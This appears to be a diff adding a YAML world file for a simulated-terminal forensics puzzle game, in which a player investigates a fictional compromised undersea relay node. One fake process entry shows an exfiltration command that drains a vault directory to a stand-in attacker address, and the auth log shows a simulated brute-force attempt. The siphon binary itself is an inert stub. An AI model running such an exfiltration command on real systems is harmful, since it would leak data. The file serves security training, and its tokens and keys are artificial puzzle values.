@@ -1,0 +1,386 @@
+world:
+  id: act1-abyssal-relay
+  title: "Act 1: Abyssal Relay Node 01"
+  act: 1
+  hostname: abyssal-relay-01
+  default_user: investigator
+  default_uid: 1000
+  default_gid: 1000
+  home_dir: /home/investigator
+  boot_time: 2099-11-14T02:41:00Z
+  motd: |
+    ================================================================
+      ABYSSAL RELAY NODE 01 — DEEP TRENCH TELEMETRY SUBNET (ACT 1)
+      Unauthorized access is logged. Telemetry link: DEGRADED.
+    ================================================================
+    Type `cat ~/README.txt` or `ls -la` to begin your investigation.
+  env:
+    PATH: /bin:/usr/bin
+    HOME: /home/investigator
+    USER: investigator
+    SHELL: /bin/sh
+    TERM: xterm-256color
+
+processes:
+  - pid: 1
+    ppid: 0
+    uid: 0
+    user: root
+    tty: "?"
+    state: Ss
+    start_time: 2099-11-14T02:41:00Z
+    command: "/sbin/init --relay-mode=deep"
+    protected: true
+  - pid: 118
+    ppid: 1
+    uid: 0
+    user: root
+    tty: "?"
+    state: Ss
+    start_time: 2099-11-14T02:41:04Z
+    command: "/usr/sbin/sshd -D"
+    protected: true
+  - pid: 247
+    ppid: 1
+    uid: 1001
+    user: sonar_svc
+    tty: "?"
+    state: Sl
+    start_time: 2099-11-14T02:41:12Z
+    command: "/opt/telemetry/sonar-daemon --listen 10.44.0.12:8443"
+    protected: false
+  - pid: 412
+    ppid: 1
+    uid: 1001
+    user: sonar_svc
+    tty: "?"
+    state: R
+    start_time: 2099-11-14T03:14:09Z
+    command: "/tmp/.cache/abyssal-exfil --drain /opt/telemetry/vault --dst 198.51.100.44:9001"
+    protected: false
+    hook_on_kill: stop_exfil
+  - pid: 509
+    ppid: 118
+    uid: 1000
+    user: investigator
+    tty: pts/0
+    state: Ss
+    start_time: 2099-11-14T03:40:00Z
+    command: "-sh"
+    protected: true
+
+hooks:
+  - id: proc_uptime
+    kind: proc_dynamic
+    description: "Dynamic /proc/uptime generator based on world boot_time"
+    trigger: read
+  - id: proc_412_cmdline
+    kind: proc_dynamic
+    description: "Dynamic /proc/412/cmdline reflecting live state of rogue PID 412"
+    trigger: read
+  - id: stop_exfil
+    kind: narrative
+    description: "Triggered when rogue process PID 412 is terminated via kill"
+    trigger: kill
+    unlock_path: /var/log/relay_alert.log
+    message: "[03:42:11] ALERT: abyssal-exfil (pid 412) terminated; exfiltration pipe severed."
+
+files:
+  - path: /
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+
+  - path: /bin
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+
+  - path: /etc
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+
+  - path: /etc/hostname
+    type: file
+    mode: "0644"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+    content: |
+      abyssal-relay-01
+
+  - path: /etc/hosts
+    type: file
+    mode: "0644"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+    content: |
+      127.0.0.1   localhost
+      10.44.0.12  abyssal-relay-01
+      10.44.0.25  hadal-core-02.internal
+
+  - path: /etc/passwd
+    type: file
+    mode: "0644"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+    content: |
+      root:x:0:0:root:/root:/bin/sh
+      investigator:x:1000:1000:Forensics Investigator:/home/investigator:/bin/sh
+      sonar_svc:x:1001:1001:Sonar Telemetry Service:/opt/telemetry:/bin/false
+
+  - path: /etc/group
+    type: file
+    mode: "0644"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+    content: |
+      root:x:0:
+      investigator:x:1000:
+      sonar_svc:x:1001:investigator
+
+  - path: /etc/relay
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+
+  - path: /etc/relay/vault
+    type: symlink
+    mode: "0777"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+    target: /opt/telemetry/vault
+
+  - path: /home
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+
+  - path: /home/investigator
+    type: dir
+    mode: "0750"
+    uid: 1000
+    gid: 1000
+    mtime: 2099-11-14T03:40:00Z
+
+  - path: /home/investigator/README.txt
+    type: file
+    mode: "0644"
+    uid: 1000
+    gid: 1000
+    mtime: 2099-11-14T03:39:00Z
+    content: |
+      INCIDENT BRIEFING — ABYSSAL-RELAY-01
+      From: Chief Engineer M. Vance
+      Time: 2099-11-14 03:38 UTC
+
+      Telemetry across Trench Sector 4 dropped at 03:14 UTC.
+      Before losing console access, Operator Reyes reported:
+        1. Strange outbound traffic from `sonar_svc` in `ps`.
+        2. Auth anomalies in `/var/log/auth.log` and kernel messages in `/var/log/syslog`.
+        3. Binary dump artifacts left under `/var/spool/telemetry/` and `/opt/telemetry/`.
+        4. The relay decryption key at `/opt/telemetry/vault/relay_key.enc` was locked down.
+
+      Your objectives for Act 1:
+        - Identify and terminate the rogue exfiltration process.
+        - Inspect the telemetry dumps (`strings`, `xxd`, `base64`) to recover the override token.
+        - Restore read permissions on `/opt/telemetry/vault/relay_key.enc` and extract the next-hop relay key.
+
+  - path: /home/investigator/.bash_history
+    type: file
+    mode: "0600"
+    uid: 1000
+    gid: 1000
+    mtime: 2099-11-14T03:35:00Z
+    content: |
+      ps aux
+      grep sonar_svc /var/log/auth.log
+      ls -la /opt/telemetry/vault
+      base64 -d /opt/telemetry/packet.b64
+      strings /var/spool/telemetry/exfil_chunk.bin
+
+  - path: /opt
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+
+  - path: /opt/telemetry
+    type: dir
+    mode: "0755"
+    uid: 1001
+    gid: 1001
+    mtime: 2099-11-14T03:14:00Z
+
+  - path: /opt/telemetry/packet.b64
+    type: file
+    mode: "0644"
+    uid: 1001
+    gid: 1001
+    mtime: 2099-11-14T03:14:15Z
+    # Decodes to:
+    # OPERATOR_OVERRIDE: check /var/spool/telemetry/exfil_chunk.bin and sever PID 412
+    content: |
+      T1BFUkFUT1JfT1ZFUlJJREU6IGNoZWNrIC92YXIvc3Bvb2wvdGVsZW1ldHJ5L2V4ZmlsX2NodW5rLmJpbiBhbmQgc2V2ZXIgUElEIDQxMgo=
+
+  - path: /opt/telemetry/vault
+    type: dir
+    mode: "0755"
+    uid: 1000
+    gid: 1000
+    mtime: 2099-11-14T03:14:30Z
+
+  - path: /opt/telemetry/vault/relay_key.enc
+    type: file
+    mode: "0000"
+    uid: 1000
+    gid: 1000
+    mtime: 2099-11-14T03:14:31Z
+    content: |
+      ACT1_COMPLETE
+      NEXT_HOP=hadal-core-02.internal
+      RELAY_KEY=ECHO-DROWNED-7749-ABYSSAL
+      NOTE=Use this key to authenticate the Act 2 submersible uplink.
+
+  - path: /proc
+    type: dir
+    mode: "0555"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+
+  - path: /proc/uptime
+    type: dynamic
+    mode: "0444"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+    hook_id: proc_uptime
+
+  - path: /proc/412
+    type: dir
+    mode: "0555"
+    uid: 1001
+    gid: 1001
+    mtime: 2099-11-14T03:14:09Z
+
+  - path: /proc/412/cmdline
+    type: dynamic
+    mode: "0444"
+    uid: 1001
+    gid: 1001
+    mtime: 2099-11-14T03:14:09Z
+    hook_id: proc_412_cmdline
+
+  - path: /tmp
+    type: dir
+    mode: "1777"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T03:14:09Z
+
+  - path: /tmp/.cache
+    type: dir
+    mode: "0755"
+    uid: 1001
+    gid: 1001
+    mtime: 2099-11-14T03:14:08Z
+
+  - path: /tmp/.cache/abyssal-exfil
+    type: file
+    mode: "0755"
+    uid: 1001
+    gid: 1001
+    mtime: 2099-11-14T03:14:08Z
+    content: |
+      #!/bin/sh
+      # Stripped relay siphon stub (inactive snapshot)
+
+  - path: /var
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T02:41:00Z
+
+  - path: /var/log
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T03:14:20Z
+
+  - path: /var/log/auth.log
+    type: file
+    mode: "0644"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T03:14:20Z
+    content: |
+      2099-11-14T03:11:02Z abyssal-relay-01 sshd[118]: Failed password for invalid user admin from 198.51.100.44 port 51204 ssh2
+      2099-11-14T03:11:19Z abyssal-relay-01 sshd[118]: Failed password for invalid user admin from 198.51.100.44 port 51209 ssh2
+      2099-11-14T03:12:44Z abyssal-relay-01 sshd[118]: Failed password for sonar_svc from 198.51.100.44 port 51240 ssh2
+      2099-11-14T03:13:51Z abyssal-relay-01 sshd[118]: Accepted publickey for sonar_svc from 198.51.100.44 port 51311 ssh2
+      2099-11-14T03:14:05Z abyssal-relay-01 sudo[398]: sonar_svc : TTY=pts/1 ; PWD=/tmp/.cache ; USER=sonar_svc ; COMMAND=/bin/sh -c chmod 0000 /opt/telemetry/vault/relay_key.enc
+      2099-11-14T03:40:00Z abyssal-relay-01 sshd[509]: Accepted publickey for investigator from 10.44.0.5 port 44120 ssh2
+
+  - path: /var/log/syslog
+    type: file
+    mode: "0644"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T03:14:35Z
+    content: |
+      2099-11-14T02:41:04Z abyssal-relay-01 systemd[1]: Started OpenBSD Secure Shell server.
+      2099-11-14T02:41:12Z abyssal-relay-01 sonar-daemon[247]: Telemetry acoustic link stabilized on 10.44.0.12:8443.
+      2099-11-14T03:14:09Z abyssal-relay-01 kernel: [ 1989.112] process 'abyssal-exfil' (pid 412) started by uid 1001
+      2099-11-14T03:14:16Z abyssal-relay-01 sonar-daemon[247]: WARN checksum mismatch in /var/spool/telemetry/exfil_chunk.bin
+      2099-11-14T03:14:31Z abyssal-relay-01 audit[412]: VAULT_LOCK path=/opt/telemetry/vault/relay_key.enc mode=0000
+
+  - path: /var/spool
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2099-11-14T03:14:16Z
+
+  - path: /var/spool/telemetry
+    type: dir
+    mode: "0755"
+    uid: 1001
+    gid: 1001
+    mtime: 2099-11-14T03:14:16Z
+
+  - path: /var/spool/telemetry/exfil_chunk.bin
+    type: file
+    mode: "0644"
+    uid: 1001
+    gid: 1001
+    mtime: 2099-11-14T03:14:16Z
+    # Binary header + embedded ASCII string:
+    # "ABYS\x00\x01\xff\xfe\x00OVERRIDE_TOKEN=ECH0-7749-DROWNED\nDST=198.51.100.44:9001\nVAULT=/opt/telemetry/vault/relay_key.enc\n\x00\xde\xad\xbe\xef"
+    content_base64: QUJZUwAB//4AT1ZFUlJJREVfVE9LRU49RUNIMC03NzQ5LURST1dORUQKRFNUPTE5OC41MS4xMDAuNDQ6OTAwMQpWQVVMVD0vb3B0L3RlbGVtZXRyeS92YXVsdC9yZWxheV9rZXkuZW5jCgDe7b7v
+
+  - path: /var/spool/telemetry/latest
+    type: symlink
+    mode: "0777"
+    uid: 1001
+    gid: 1001
+    mtime: 2099-11-14T03:14:17Z
+    target: /var/spool/telemetry/exfil_chunk.bin
